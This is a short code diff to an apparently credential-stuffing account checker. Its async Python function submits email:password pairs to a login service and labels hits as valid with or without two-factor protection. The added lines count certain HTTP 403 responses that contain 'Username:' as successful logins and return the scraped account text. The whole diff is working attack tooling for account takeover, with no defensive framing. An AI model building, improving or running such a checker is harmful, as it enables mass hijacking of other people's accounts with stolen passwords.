@@ -91,10 +91,18 @@ async def _check_one(session: aiohttp.ClientSession, email: str, password: str) 
         ticket = data.get("ticket")
         pid    = data.get("profileId") or data.get("userId")
         
+        # If we got a ticket, it's valid
         if ticket:
             return "VALID_NFA", f"{email}:{password} | UID:{pid}"
         if twofa:
             return "VALID_2FA", f"{email}:{password}"
+            
+        # IF it's a 403 Shipyard error BUT the text contains "Username:"
+        # It means the script already pulled the data successfully before the 403
+        if status == 403 and "Username:" in text:
+            # Clean up the text to remove the ugly 403 JSON at the end
+            clean_text = text.split("HTTP 403")[0].strip()
+            return "VALID_NFA", f"{clean_text}"
             
         # If it's not valid, return the exact error so we can debug
         return "DEBUG", f"{email}:{password} | HTTP {status} | {text[:100]}"
